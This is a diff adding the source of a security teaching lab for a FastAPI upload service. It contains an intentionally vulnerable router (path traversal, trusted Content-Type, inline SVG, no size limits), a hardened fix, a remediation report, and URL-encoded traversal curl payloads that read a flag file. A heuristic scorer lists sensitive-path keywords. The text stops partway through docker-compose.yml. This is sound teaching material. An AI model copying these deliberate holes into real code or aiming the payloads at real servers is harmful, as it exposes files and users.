@@ -1,0 +1,1118 @@
+WEB SECURITY LAB 1: FULL PROJECT SOURCE
+Stack: Python FastAPI + PostgreSQL + Docker
+Files included:
+  - .env.example
+  - .gitignore
+  - Dockerfile
+  - README.md
+  - REMEDIATION_REPORT.md
+  - app/__init__.py
+  - app/config.py
+  - app/db.py
+  - app/main.py
+  - app/models.py
+  - app/risk.py
+  - app/routers/__init__.py
+  - app/routers/admin.py
+  - app/routers/fixed_upload.py
+  - app/routers/vulnerable_upload.py
+  - app/static/admin.html
+  - docker-compose.yml
+  - exploits/exploit_path_traversal.py
+  - requirements.txt
+  - scripts/seed_flag.py
+  - scripts/verify_exploit.sh
+  - scripts/verify_fix.sh
+
+
+==================================================================
+FILE: .env.example
+==================================================================
+# copy to .env and edit
+STUDENT_ID=your_student_id
+ADMIN_API_KEY=replace-with-a-long-random-string
+
+
+==================================================================
+FILE: .gitignore
+==================================================================
+__pycache__/
+*.pyc
+.env
+.venv/
+storage/
+data/
+evidence/*.log
+
+
+==================================================================
+FILE: Dockerfile
+==================================================================
+FROM python:3.12-slim
+
+ENV PYTHONDONTWRITEBYTECODE=1 PYTHONUNBUFFERED=1
+WORKDIR /app
+
+COPY requirements.txt .
+RUN pip install --no-cache-dir -r requirements.txt
+
+COPY app ./app
+COPY scripts ./scripts
+
+EXPOSE 8000
+CMD ["uvicorn", "app.main:app", "--host", "0.0.0.0", "--port", "8000"]
+
+
+==================================================================
+FILE: README.md
+==================================================================
+# Web Security Lab 1: Vulnerable File Upload → Exploit → Fix
+
+> ⚠️ `app/routers/vulnerable_upload.py` is **intentionally insecure**. The app is bound
+> to `127.0.0.1` only. Do not expose it to a network.
+
+## 1. Stack
+
+| Part | Choice | Why |
+|---|---|---|
+| Web | Python 3.12 + **FastAPI** | Small code, auto-generated `/docs` UI for manual testing |
+| DB | **PostgreSQL 16** | Stores the flag (hashed lookup), upload metadata and the audit log |
+| Runtime | **Docker Compose** | Same paths on every machine, so the exploit is reproducible |
+| Image handling | Pillow + `filetype` | Magic-byte detection and re-encoding in the fixed version |
+
+**What's different (UploadSentinel):** both endpoints score every request with the same
+risk heuristics (`app/risk.py`) and log it to Postgres. The `/admin` dashboard shows the
+same attack side by side: **detected but served** on the vulnerable endpoint, **detected and
+blocked** on the fixed one. It also checks the flag's integrity using its SHA-256 hash and
+counts how many times the vulnerable endpoint served the flag file, without ever exposing
+the flag itself over HTTP.
+
+## 2. Scenario and threat model
+
+*"DocuDrop"* lets users upload an **avatar** (PNG/JPEG) or an **invoice** (PDF) and view
+it later at a link. **Attacker:** any anonymous internet user who can send HTTP requests
+(no account needed, since upload and download are unauthenticated). **What they can do:**
+choose any filename, `Content-Type` header and file body, and request any download path.
+**Goal:** read server-side secrets, specifically the instance flag at `/data/secret.flag`, which
+sits outside the upload directory. A secondary goal is storing active content (SVG/HTML) that
+runs in other users' browsers. **Assets:** the flag file, the `secrets` table, and
+other users' uploads. **Out of scope:** DoS against Postgres and container escape.
+
+## 3. Layout
+
+```
+app/
+  main.py                      FastAPI app, routers, DB init
+  routers/vulnerable_upload.py INTENTIONALLY VULNERABLE (V1–V4)
+  routers/fixed_upload.py      hardened version (F1–F4)
+  routers/admin.py             UploadSentinel audit + flag integrity
+  risk.py                      heuristic risk scorer
+  static/admin.html            dashboard page
+scripts/seed_flag.py           creates FLAG-<student_id>-<random>
+scripts/verify_exploit.sh      PASS = exploit works on vulnerable
+scripts/verify_fix.sh          PASS = exploit blocked + upload still works
+exploits/exploit_path_traversal.py   PoC (stdlib only)
+REMEDIATION_REPORT.md
+```
+
+## 4. Run it
+
+Requirements: Docker with Compose v2, `curl`, `python3` (stdlib only on the host).
+
+```bash
+cp .env.example .env              # set STUDENT_ID=<your id> and ADMIN_API_KEY
+docker compose up -d --build      # app on http://127.0.0.1:8000, Postgres internal only
+docker compose exec app python scripts/seed_flag.py   # prints the flag; rerun to rotate it
+```
+
+**Ports:** app `127.0.0.1:8000`. Postgres `5432` is only reachable inside the compose network.
+**Student id:** comes from `STUDENT_ID` in `.env` and appears in the flag as `FLAG-<STUDENT_ID>-<16 hex>`.
+
+## 5. Exploit and verify
+
+```bash
+python3 exploits/exploit_path_traversal.py          # prints FLAG CAPTURED: ...
+./scripts/verify_exploit.sh                          # exit 0 = vulnerable leaks the flag
+./scripts/verify_fix.sh                              # exit 0 = fixed blocks it, PNG upload still works
+```
+
+Raw curl equivalent:
+```bash
+curl -s "http://127.0.0.1:8000/vulnerable/files/..%2F..%2F..%2Fdata%2Fsecret.flag"   # flag
+curl -s "http://127.0.0.1:8000/fixed/files/..%2F..%2F..%2Fdata%2Fsecret.flag"        # 404
+```
+
+Both verify scripts save a timestamped log to `evidence/`. For the screenshot deliverable,
+run `verify_exploit.sh` in a terminal and capture it. Then open
+`http://127.0.0.1:8000/admin` (enter your `ADMIN_API_KEY`) and capture the dashboard too.
+
+Server logs: `docker compose logs app`.
+Reset everything: `docker compose down -v`.
+
+
+==================================================================
+FILE: REMEDIATION_REPORT.md
+==================================================================
+# Remediation Report: Web Security Lab 1 (File Upload)
+
+**Student:** `<STUDENT_ID>`  **Date:** `<date>`  **App:** FastAPI + PostgreSQL (Docker)
+
+## 1. Summary
+
+The upload service (`vulnerable_upload.py`) used the client-supplied filename to build
+filesystem paths. An unauthenticated attacker could read any file the app process
+could reach, including the instance flag at `/data/secret.flag`. Three more weaknesses made
+things worse: file types were trusted from the client's Content-Type header, SVG was served inline, and
+there were no size limits. The fixed version (`fixed_upload.py`) never derives a path from user
+input. It identifies files by their bytes, re-encodes images, and returns downloads as
+non-executable attachments. Automated checks confirm the exploit no longer works and
+normal uploads still do.
+
+**Severity:** High (CWE-22 path traversal + CWE-434 unrestricted upload). No authentication is needed.
+
+## 2. Exploit steps and evidence
+
+1. `docker compose exec app python scripts/seed_flag.py` → `FLAG-<id>-<random>` written to `/data/secret.flag`.
+2. Send `GET /vulnerable/files/..%2F..%2F..%2Fdata%2Fsecret.flag`. The `%2F` encoding stops the client
+   from collapsing `../`. The server decodes it and builds `/app/storage/vulnerable/../../../data/secret.flag`, which resolves to `/data/secret.flag`.
+3. Response: `HTTP 200 text/plain`, body = the flag.
+
+```
+>>> GET http://localhost:8000/vulnerable/files/..%2F..%2F..%2Fdata%2Fsecret.flag
+<<< HTTP 200  content-type: text/plain; charset=utf-8
+FLAG CAPTURED: FLAG-demo01-2a63711ec406444d
+RESULT: PASS: vulnerable endpoint leaks the seeded flag
+```
+*(Screenshot: `evidence/<screenshot>.png`; logs: `evidence/verify_exploit_*.log`)*
+
+UploadSentinel audit entry for the same request: `vulnerable download risk=75 served
+"parent-directory traversal (..); targets sensitive location"`. The attack was **detected
+but not stopped**, which shows that logging alone is not a fix.
+
+## 3. Root cause
+
+| # | Mistake (vulnerable_upload.py) | Consequence |
+|---|---|---|
+| V1 | `STORAGE_DIR / file.filename` and `STORAGE_DIR / filename` with no normalisation or containment check | Arbitrary file read (download) and arbitrary write/overwrite (upload) |
+| V2 | Type check = `file.content_type in ALLOWED` (a header the client controls) | Any bytes can be stored as "image/png" |
+| V3 | SVG allowed, served inline with its guessed MIME type | Stored XSS in the app's origin |
+| V4 | `await file.read()` with no cap, no pixel limit | Memory/disk exhaustion, decompression bombs |
+
+The underlying design flaw: **user input was used as a filesystem identifier.**
+
+## 4. Fixes and why they work
+
+| Fix | Change in fixed_upload.py | Why it works |
+|---|---|---|
+| F1 | Store as `<uuid4>.<ext>`. Download by UUID through the `fixed_uploads` table. Check `resolve().is_relative_to(STORAGE_DIR)` before every read | The attacker never controls any part of a path. The containment check is a second layer of defence in case that ever breaks |
+| F2 | `filetype.guess()` on the bytes; allowlist png/jpg/pdf; images decoded and **re-encoded** with Pillow | The type comes from the file's content, not its label. Re-encoding drops EXIF/GPS, appended polyglot payloads and malformed chunks |
+| F3 | SVG/HTML rejected. Responses use `Content-Disposition: attachment`, `X-Content-Type-Options: nosniff`, `CSP: default-src 'none'; sandbox` | Even if a file slipped through, the browser will not render or run it |
+| F4 | 5 MiB cap (`read(max+1)`), `Image.MAX_IMAGE_PIXELS`, max side 4096 | Bounds memory and CPU per request |
+
+**Verification** (`scripts/verify_fix.sh`, all PASS): traversal → 404 with no flag; HTML disguised as PNG → 400;
+SVG → 400; real PNG upload → 200 and download → 200 with valid PNG magic bytes; attachment and nosniff
+headers present.
+
+## 5. Hardening recommendations
+
+1. **Headers:** set `nosniff`, a strict CSP and `Content-Disposition: attachment` on all user content.
+   Better still, serve uploads from a **separate cookieless domain** (e.g. `usercontent.example`) so that stored XSS
+   cannot reach session cookies.
+2. **Storage policy:** keep uploads outside the web root and the app directory, use random names, and keep
+   metadata in the DB. Run the app as a non-root user with a read-only root filesystem, and keep secrets
+   unreadable by that user. Object storage (S3/MinIO) with pre-signed URLs removes path handling entirely.
+3. **Image re-encoding:** always decode and re-encode images. Enforce pixel and size limits. Do it in a
+   worker with memory/CPU limits. For PDFs, add sanitisation (e.g. `qpdf`) and antivirus scanning (ClamAV).
+4. **Logging and detection:** keep the UploadSentinel audit trail. Alert when risk ≥ 50 and on any read of a
+   sensitive path, and rate-limit or block IPs that send repeated high-risk requests. Detection must sit alongside
+   prevention: the vulnerable endpoint logged the attack and still leaked the flag.
+5. **Auth and rate limits:** require authentication for uploads, enforce per-user quotas, and make
+   downloads check ownership (prevents IDOR between users).
+
+
+==================================================================
+FILE: app/__init__.py
+==================================================================
+
+
+==================================================================
+FILE: app/config.py
+==================================================================
+from pydantic_settings import BaseSettings, SettingsConfigDict
+
+
+class Settings(BaseSettings):
+    model_config = SettingsConfigDict(env_file=".env", extra="ignore")
+
+    database_url: str = "postgresql+psycopg2://labuser:labpass@db:5432/labdb"
+    student_id: str = "changeme"
+    secret_flag_path: str = "/data/secret.flag"
+    vulnerable_storage_dir: str = "/app/storage/vulnerable"
+    fixed_storage_dir: str = "/app/storage/fixed"
+    admin_api_key: str = "change-me-admin-key"
+    max_upload_bytes: int = 5 * 1024 * 1024     # 5 MiB
+    max_image_pixels: int = 20_000_000          # decompression-bomb guard
+    max_image_side: int = 4096
+
+
+settings = Settings()
+
+
+==================================================================
+FILE: app/db.py
+==================================================================
+import time
+
+from sqlalchemy import create_engine, text
+from sqlalchemy.exc import OperationalError
+from sqlalchemy.orm import declarative_base, sessionmaker
+
+from .config import settings
+
+engine = create_engine(settings.database_url, pool_pre_ping=True)
+SessionLocal = sessionmaker(bind=engine, autoflush=False, autocommit=False)
+Base = declarative_base()
+
+
+def wait_for_db(retries: int = 30, delay: float = 1.0) -> None:
+    for _ in range(retries):
+        try:
+            with engine.connect() as conn:
+                conn.execute(text("SELECT 1"))
+            return
+        except OperationalError:
+            time.sleep(delay)
+    raise RuntimeError("database not reachable")
+
+
+def get_db():
+    db = SessionLocal()
+    try:
+        yield db
+    finally:
+        db.close()
+
+
+==================================================================
+FILE: app/main.py
+==================================================================
+from contextlib import asynccontextmanager
+from pathlib import Path
+
+from fastapi import FastAPI
+
+from .config import settings
+from .db import Base, engine, wait_for_db
+from .routers import admin, fixed_upload, vulnerable_upload
+
+
+@asynccontextmanager
+async def lifespan(_: FastAPI):
+    wait_for_db()
+    Base.metadata.create_all(bind=engine)
+    for d in (settings.vulnerable_storage_dir, settings.fixed_storage_dir):
+        Path(d).mkdir(parents=True, exist_ok=True)
+    yield
+
+
+app = FastAPI(title="Web Security Lab 1: File Upload (UploadSentinel)", lifespan=lifespan)
+app.include_router(vulnerable_upload.router)
+app.include_router(fixed_upload.router)
+app.include_router(admin.router)
+
+
+@app.get("/health")
+def health():
+    return {"status": "ok"}
+
+
+@app.get("/")
+def index():
+    return {
+        "lab": "Web Security Lab 1: file upload",
+        "student_id": settings.student_id,
+        "endpoints": {
+            "POST /vulnerable/upload": "intentionally insecure",
+            "GET  /vulnerable/files/{filename}": "intentionally insecure",
+            "POST /fixed/upload": "hardened",
+            "GET  /fixed/files/{uuid}": "hardened",
+            "GET  /admin": "UploadSentinel dashboard (X-Admin-Key)",
+        },
+    }
+
+
+==================================================================
+FILE: app/models.py
+==================================================================
+import uuid
+
+from sqlalchemy import BigInteger, Boolean, Column, DateTime, Integer, String, func
+from sqlalchemy.dialects.postgresql import UUID
+
+from .db import Base
+
+
+class UploadEvent(Base):
+    """Audit trail for every upload/download on BOTH endpoints."""
+    __tablename__ = "upload_events"
+
+    id = Column(Integer, primary_key=True)
+    endpoint = Column(String(16), nullable=False)          # vulnerable | fixed
+    action = Column(String(16), nullable=False)            # upload | download
+    client_ip = Column(String(64))
+    requested_path = Column(String(1024))
+    resolved_path = Column(String(1024))
+    content_type_claimed = Column(String(128))
+    content_type_detected = Column(String(128))
+    bytes = Column(BigInteger)
+    blocked = Column(Boolean, default=False)
+    risk_score = Column(Integer, default=0)
+    reasons = Column(String(512))
+    created_at = Column(DateTime(timezone=True), server_default=func.now())
+
+
+class FixedUpload(Base):
+    """Metadata for files accepted by the hardened endpoint."""
+    __tablename__ = "fixed_uploads"
+
+    id = Column(UUID(as_uuid=True), primary_key=True, default=uuid.uuid4)
+    original_filename = Column(String(512))
+    stored_name = Column(String(64), nullable=False)
+    content_type = Column(String(128), nullable=False)
+    sha256 = Column(String(64), nullable=False)
+    size = Column(BigInteger, nullable=False)
+    created_at = Column(DateTime(timezone=True), server_default=func.now())
+
+
+class Secret(Base):
+    """Seeded flag. Plaintext is never served over HTTP; only its hash."""
+    __tablename__ = "secrets"
+
+    id = Column(Integer, primary_key=True)
+    label = Column(String(64), unique=True, nullable=False)
+    flag = Column(String(256), nullable=False)
+    flag_sha256 = Column(String(64), nullable=False)
+    created_at = Column(DateTime(timezone=True), server_default=func.now())
+
+
+==================================================================
+FILE: app/risk.py
+==================================================================
+"""
+risk.py — "UploadSentinel": a tiny heuristic risk scorer.
+
+This is the lab's innovation piece. Both endpoints score every request with
+the same signals and write the result to the Postgres audit log. The point it
+demonstrates: the vulnerable endpoint *detects* the attack (high score in the
+log) but still serves the file, while the fixed endpoint both detects and
+*blocks*. Detection without prevention is not a fix.
+"""
+from urllib.parse import unquote
+
+SIGNALS = [
+    # (weight, reason, predicate on the decoded name)
+    (50, "parent-directory traversal (..)", lambda s: ".." in s),
+    (40, "absolute path", lambda s: s.startswith("/") or (len(s) > 1 and s[1] == ":")),
+    (30, "backslash separator", lambda s: "\\" in s),
+    (30, "null byte", lambda s: "\x00" in s),
+    (25, "targets sensitive location", lambda s: any(
+        k in s.lower() for k in ("secret", "flag", "/etc/", "/proc/", ".env"))),
+    (20, "double extension", lambda s: s.count(".") >= 2 and not s.startswith(".")),
+    (20, "script-capable extension", lambda s: s.lower().rsplit(".", 1)[-1] in {
+        "svg", "html", "htm", "xhtml", "js", "php", "py", "sh", "phtml"}),
+]
+
+
+def score_name(name: str | None) -> tuple[int, list[str]]:
+    if not name:
+        return 0, []
+    decoded = unquote(unquote(name))  # catch single and double URL-encoding
+    total, reasons = 0, []
+    if decoded != name:
+        total, reasons = 10, ["url-encoded path"]
+    for weight, reason, pred in SIGNALS:
+        if pred(decoded):
+            total += weight
+            reasons.append(reason)
+    return min(total, 100), reasons
+
+
+def score_type_mismatch(claimed: str | None, detected: str | None) -> tuple[int, list[str]]:
+    if claimed and claimed != detected:
+        return 35, [f"content-type mismatch (claimed {claimed}, bytes say {detected})"]
+    return 0, []
+
+
+==================================================================
+FILE: app/routers/__init__.py
+==================================================================
+
+
+==================================================================
+FILE: app/routers/admin.py
+==================================================================
+"""
+admin.py — UploadSentinel dashboard (the lab's innovation piece).
+
+GET /admin/audit           JSON: every event, risk score, blocked or not,
+                           and a side-by-side vulnerable vs fixed summary.
+GET /admin/flag-integrity  SHA-256 of the seeded flag (never the plaintext),
+                           plus whether the flag file was ever served.
+GET /admin                 Small HTML page that renders /admin/audit.
+
+All routes need the X-Admin-Key header (the HTML page asks for it).
+"""
+import hashlib
+import hmac
+from pathlib import Path
+
+from fastapi import APIRouter, Depends, Header, HTTPException
+from fastapi.responses import HTMLResponse
+from sqlalchemy import func, select
+from sqlalchemy.orm import Session
+
+from ..config import settings
+from ..db import get_db
+from ..models import Secret, UploadEvent
+
+router = APIRouter(prefix="/admin", tags=["admin"])
+
+
+def require_admin(x_admin_key: str = Header(default="")):
+    if not hmac.compare_digest(x_admin_key, settings.admin_api_key):
+        raise HTTPException(401, "missing or invalid X-Admin-Key")
+
+
+@router.get("/audit", dependencies=[Depends(require_admin)])
+def audit(db: Session = Depends(get_db)):
+    events = db.scalars(select(UploadEvent).order_by(UploadEvent.id.desc()).limit(200)).all()
+
+    summary = {}
+    for ep in ("vulnerable", "fixed"):
+        rows = db.execute(
+            select(
+                func.count(),
+                func.count().filter(UploadEvent.risk_score >= 50),
+                func.count().filter(UploadEvent.blocked.is_(True)),
+            ).where(UploadEvent.endpoint == ep)
+        ).one()
+        summary[ep] = {"events": rows[0], "high_risk": rows[1], "blocked": rows[2]}
+
+    return {
+        "summary": summary,
+        "events": [{
+            "id": e.id, "at": e.created_at.isoformat() if e.created_at else None,
+            "endpoint": e.endpoint, "action": e.action, "ip": e.client_ip,
+            "requested": e.requested_path, "resolved": e.resolved_path,
+            "claimed": e.content_type_claimed, "detected": e.content_type_detected,
+            "risk": e.risk_score, "blocked": e.blocked, "reasons": e.reasons,
+        } for e in events],
+    }
+
+
+@router.get("/flag-integrity", dependencies=[Depends(require_admin)])
+def flag_integrity(db: Session = Depends(get_db)):
+    secret = db.scalars(select(Secret).where(Secret.label == "primary")).first()
+    if secret is None:
+        raise HTTPException(404, "flag not seeded yet")
+
+    path = Path(settings.secret_flag_path)
+    on_disk = path.read_text().strip() if path.is_file() else None
+    disk_hash = hashlib.sha256(on_disk.encode()).hexdigest() if on_disk else None
+
+    leaks = db.scalar(select(func.count()).where(
+        UploadEvent.action == "download",
+        UploadEvent.blocked.is_(False),
+        UploadEvent.resolved_path.like("%secret.flag%"),
+    ))
+    return {
+        "db_sha256": secret.flag_sha256,
+        "disk_sha256": disk_hash,
+        "consistent": disk_hash == secret.flag_sha256,
+        "times_served_by_vulnerable_endpoint": leaks,
+        "seeded_at": secret.created_at.isoformat() if secret.created_at else None,
+    }
+
+
+@router.get("", response_class=HTMLResponse, include_in_schema=False)
+def dashboard():
+    return (Path(__file__).resolve().parent.parent / "static" / "admin.html").read_text()
+
+
+==================================================================
+FILE: app/routers/fixed_upload.py
+==================================================================
+"""
+fixed_upload.py — hardened version of vulnerable_upload.py.
+
+  F1 (fixes V1)  The client filename never touches the filesystem. Files are
+                 stored as <uuid4>.<ext>, looked up by UUID through Postgres,
+                 and the resolved path is checked to be inside the storage
+                 root before every read.
+  F2 (fixes V2)  The type comes from the file's magic bytes, not the header.
+                 Images are fully decoded and re-encoded with Pillow, which
+                 drops EXIF/XMP metadata and any appended (polyglot) payload.
+  F3 (fixes V3)  SVG/HTML are rejected. Responses are sent as attachments
+                 with nosniff and a sandboxing CSP.
+  F4 (fixes V4)  Size cap, pixel-count cap (decompression bombs) and a
+                 maximum side length.
+"""
+import hashlib
+import io
+import uuid
+from pathlib import Path
+
+import filetype
+from fastapi import APIRouter, Depends, File, HTTPException, Request, UploadFile
+from fastapi.responses import FileResponse
+from PIL import Image
+from sqlalchemy.orm import Session
+
+from ..config import settings
+from ..db import get_db
+from ..models import FixedUpload, UploadEvent
+from ..risk import score_name, score_type_mismatch
+
+router = APIRouter(prefix="/fixed", tags=["fixed"])
+
+STORAGE_DIR = Path(settings.fixed_storage_dir).resolve()
+ALLOWED = {  # detected extension -> canonical MIME
+    "png": "image/png",
+    "jpg": "image/jpeg",
+    "pdf": "application/pdf",
+}
+Image.MAX_IMAGE_PIXELS = settings.max_image_pixels
+
+SAFE_HEADERS = {
+    "X-Content-Type-Options": "nosniff",
+    "Content-Security-Policy": "default-src 'none'; sandbox",
+    "Cache-Control": "private, no-store",
+}
+
+
+def _log(db, request, action, requested, resolved, claimed, detected, size, blocked, extra=()):
+    score, reasons = score_name(requested)
+    s2, r2 = score_type_mismatch(claimed, detected) if action == "upload" else (0, [])
+    reasons = reasons + r2 + list(extra)
+    db.add(UploadEvent(
+        endpoint="fixed", action=action,
+        client_ip=request.client.host if request.client else None,
+        requested_path=requested, resolved_path=str(resolved) if resolved else None,
+        content_type_claimed=claimed, content_type_detected=detected,
+        bytes=size, blocked=blocked, risk_score=min(score + s2, 100),
+        reasons="; ".join(reasons) or None,
+    ))
+    db.commit()
+
+
+def _reencode(raw: bytes, ext: str) -> bytes:
+    try:
+        img = Image.open(io.BytesIO(raw))
+        img.load()
+    except Exception:
+        raise HTTPException(400, "not a valid image")
+    if max(img.size) > settings.max_image_side:
+        raise HTTPException(400, "image dimensions too large")
+    out = io.BytesIO()
+    if ext == "jpg":
+        img.convert("RGB").save(out, format="JPEG", quality=90)
+    else:
+        img.convert("RGBA").save(out, format="PNG")
+    return out.getvalue()
+
+
+@router.post("/upload")
+async def upload(request: Request, file: UploadFile = File(...), db: Session = Depends(get_db)):
+    raw = await file.read(settings.max_upload_bytes + 1)
+    if len(raw) > settings.max_upload_bytes:
+        _log(db, request, "upload", file.filename, None, file.content_type, None,
+             len(raw), True, ["over size limit"])
+        raise HTTPException(413, "file too large")
+
+    kind = filetype.guess(raw)
+    ext = kind.extension if kind else None
+    detected = ALLOWED.get(ext)
+    if detected is None:
+        _log(db, request, "upload", file.filename, None, file.content_type,
+             kind.mime if kind else "unknown", len(raw), True, ["type not allowed by content"])
+        raise HTTPException(400, "file type not allowed (checked by content, not by name)")
+
+    if ext in ("png", "jpg"):
+        raw = _reencode(raw, ext)
+
+    file_id = uuid.uuid4()
+    stored_name = f"{file_id.hex}.{ext}"
+    dest = STORAGE_DIR / stored_name
+    STORAGE_DIR.mkdir(parents=True, exist_ok=True)
+    dest.write_bytes(raw)
+
+    db.add(FixedUpload(
+        id=file_id, original_filename=(file.filename or "")[:255], stored_name=stored_name,
+        content_type=detected, sha256=hashlib.sha256(raw).hexdigest(), size=len(raw),
+    ))
+    _log(db, request, "upload", file.filename, dest, file.content_type, detected, len(raw), False)
+    return {"id": str(file_id), "content_type": detected, "size": len(raw),
+            "url": f"/fixed/files/{file_id}"}
+
+
+@router.get("/files/{file_id:path}")  # :path only so rejected attempts get logged
+def download(file_id: str, request: Request, db: Session = Depends(get_db)):
+    try:
+        fid = uuid.UUID(file_id)
+    except ValueError:
+        _log(db, request, "download", file_id, None, None, None, None, True, ["not a UUID"])
+        raise HTTPException(404, "not found")
+
+    record = db.get(FixedUpload, fid)
+    if record is None:
+        _log(db, request, "download", file_id, None, None, None, None, True, ["unknown id"])
+        raise HTTPException(404, "not found")
+
+    path = (STORAGE_DIR / record.stored_name).resolve()
+    if not path.is_relative_to(STORAGE_DIR) or not path.is_file():
+        _log(db, request, "download", file_id, path, None, None, None, True, ["escapes storage root"])
+        raise HTTPException(404, "not found")
+
+    _log(db, request, "download", file_id, path, None, record.content_type, record.size, False)
+    safe_name = f"{fid.hex}.{record.stored_name.rsplit('.', 1)[-1]}"
+    return FileResponse(path, media_type=record.content_type, filename=safe_name,
+                        content_disposition_type="attachment", headers=SAFE_HEADERS)
+
+
+==================================================================
+FILE: app/routers/vulnerable_upload.py
+==================================================================
+"""
+vulnerable_upload.py — INTENTIONALLY INSECURE. Web Security Lab 1 only.
+Never deploy this outside the lab's Docker network.
+
+Deliberate mistakes (each is fixed in fixed_upload.py):
+  V1  Client filename is trusted to build the storage path: no normalisation,
+      no allowlist, no containment check (CWE-22 path traversal). Affects
+      both upload (write) and download (read).
+  V2  File type is "validated" only from the client-controlled Content-Type
+      header. The bytes are never inspected (CWE-434).
+  V3  SVG is accepted and served back inline as image/svg+xml, so an SVG with
+      <script> runs in the app's origin (stored XSS).
+  V4  No size limit and no image dimension limit.
+
+The UploadSentinel score is still computed and logged here, to show that
+detection alone does not stop the attack.
+"""
+from pathlib import Path
+
+from fastapi import APIRouter, Depends, File, HTTPException, Request, UploadFile
+from fastapi.responses import FileResponse
+from sqlalchemy.orm import Session
+
+from ..config import settings
+from ..db import get_db
+from ..models import UploadEvent
+from ..risk import score_name
+
+router = APIRouter(prefix="/vulnerable", tags=["vulnerable"])
+
+ALLOWED_CONTENT_TYPES = {"image/png", "image/jpeg", "image/svg+xml", "application/pdf"}
+STORAGE_DIR = Path(settings.vulnerable_storage_dir)
+
+
+def _log(db, request, action, requested, resolved, claimed, size):
+    score, reasons = score_name(requested)
+    db.add(UploadEvent(
+        endpoint="vulnerable", action=action,
+        client_ip=request.client.host if request.client else None,
+        requested_path=requested, resolved_path=str(resolved),
+        content_type_claimed=claimed, bytes=size,
+        blocked=False,                      # vulnerable side never blocks
+        risk_score=score, reasons="; ".join(reasons) or None,
+    ))
+    db.commit()
+
+
+@router.post("/upload")
+async def upload(request: Request, file: UploadFile = File(...), db: Session = Depends(get_db)):
+    # V2: only the header the client sent is checked.
+    if file.content_type not in ALLOWED_CONTENT_TYPES:
+        raise HTTPException(400, f"content type {file.content_type} not allowed")
+
+    data = await file.read()                # V4: unbounded read
+
+    dest = STORAGE_DIR / file.filename      # V1: raw client filename
+    dest.parent.mkdir(parents=True, exist_ok=True)
+    dest.write_bytes(data)
+
+    _log(db, request, "upload", file.filename, dest, file.content_type, len(data))
+    return {"stored_as": file.filename, "url": f"/vulnerable/files/{file.filename}"}
+
+
+@router.get("/files/{filename:path}")
+def download(filename: str, request: Request, db: Session = Depends(get_db)):
+    target = STORAGE_DIR / filename         # V1: no containment check
+    _log(db, request, "download", filename, target, None, None)
+
+    if not target.is_file():
+        raise HTTPException(404, "not found")
+    # V3: guessed media type, served inline (SVG executes in our origin).
+    return FileResponse(target)
+
+
+==================================================================
+FILE: app/static/admin.html
+==================================================================
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>UploadSentinel: audit dashboard</title>
+<style>
+  body { font: 14px/1.45 system-ui, sans-serif; margin: 2rem; color: #1d1d1f; background: #fafafa; }
+  h1 { font-size: 1.3rem; margin: 0 0 .25rem; }
+  .sub { color: #666; margin-bottom: 1.5rem; }
+  .cards { display: flex; gap: 1rem; margin-bottom: 1.5rem; flex-wrap: wrap; }
+  .card { background: #fff; border: 1px solid #e3e3e3; border-radius: 8px; padding: 1rem 1.25rem; min-width: 240px; }
+  .card h2 { font-size: .95rem; margin: 0 0 .5rem; }
+  .num { font-size: 1.4rem; font-variant-numeric: tabular-nums; }
+  table { border-collapse: collapse; width: 100%; background: #fff; }
+  th, td { text-align: left; padding: .4rem .6rem; border-bottom: 1px solid #eee; vertical-align: top; }
+  th { background: #f2f2f2; font-weight: 600; }
+  td.mono { font-family: ui-monospace, monospace; font-size: 12px; word-break: break-all; }
+  .hi { background: #fdecea; } .mid { background: #fff7e0; }
+  .tag { padding: 1px 6px; border-radius: 4px; font-size: 12px; }
+  .blocked { background: #e3f4e8; color: #1b6b34; } .served { background: #fbe3e3; color: #9b1c1c; }
+  #err { color: #9b1c1c; }
+</style>
+</head>
+<body>
+<h1>UploadSentinel</h1>
+<div class="sub">Every upload and download on both endpoints, scored by the same heuristics. The vulnerable side only <em>detects</em>; the fixed side detects <em>and blocks</em>.</div>
+<div id="err"></div>
+<div class="cards" id="cards"></div>
+<div class="cards" id="integrity"></div>
+<table>
+  <thead><tr><th>#</th><th>time</th><th>endpoint</th><th>action</th><th>requested</th><th>risk</th><th>outcome</th><th>reasons</th></tr></thead>
+  <tbody id="rows"></tbody>
+</table>
+<script>
+const key = sessionStorage.getItem("adminKey") || prompt("X-Admin-Key");
+sessionStorage.setItem("adminKey", key);
+const h = { "X-Admin-Key": key };
+const esc = s => String(s ?? "").replace(/[&<>"']/g, c => ({ "&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;" }[c]));
+
+async function load() {
+  const r = await fetch("/admin/audit", { headers: h });
+  if (!r.ok) { document.getElementById("err").textContent = "audit: HTTP " + r.status; return; }
+  const d = await r.json();
+  document.getElementById("cards").innerHTML = ["vulnerable", "fixed"].map(ep => {
+    const s = d.summary[ep];
+    return `<div class="card"><h2>${ep}</h2>
+      events <span class="num">${s.events}</span> ·
+      high-risk <span class="num">${s.high_risk}</span> ·
+      blocked <span class="num">${s.blocked}</span></div>`;
+  }).join("");
+  document.getElementById("rows").innerHTML = d.events.map(e => `
+    <tr class="${e.risk >= 50 ? "hi" : e.risk >= 20 ? "mid" : ""}">
+      <td>${e.id}</td><td>${esc((e.at || "").slice(11, 19))}</td>
+      <td>${esc(e.endpoint)}</td><td>${esc(e.action)}</td>
+      <td class="mono">${esc(e.requested)}</td><td>${e.risk}</td>
+      <td><span class="tag ${e.blocked ? "blocked" : "served"}">${e.blocked ? "blocked" : "served"}</span></td>
+      <td>${esc(e.reasons)}</td></tr>`).join("");
+
+  const fi = await fetch("/admin/flag-integrity", { headers: h });
+  if (fi.ok) {
+    const f = await fi.json();
+    document.getElementById("integrity").innerHTML = `<div class="card"><h2>flag integrity</h2>
+      db ↔ disk hash match: <b>${f.consistent}</b><br>
+      served by vulnerable endpoint: <span class="num">${f.times_served_by_vulnerable_endpoint}</span> time(s)<br>
+      <span class="mono">${esc(f.db_sha256.slice(0, 16))}…</span></div>`;
+  }
+}
+load(); setInterval(load, 5000);
+</script>
+</body>
+</html>
+
+
+==================================================================
+FILE: docker-compose.yml
+==================================================================
+services:
+  db:
+    image: postgres:16-alpine
+    environment:
+      POSTGRES_USER: labuser
+      POSTGRES_PASSWORD: labpass
+      POSTGRES_DB: labdb
+    volumes:
+      - pgdata:/var/lib/postgresql/data
+    healthcheck:
+      test: ["CMD-SHELL", "pg_isready -U labuser -d labdb"]
+      interval: 3s
+      timeout: 3s
+      retries: 20
+    # not published to the host: only the app can reach it
+
+  app:
+    build: .
+    depends_on:
+      db:
+        condition: service_healthy
+    environment:
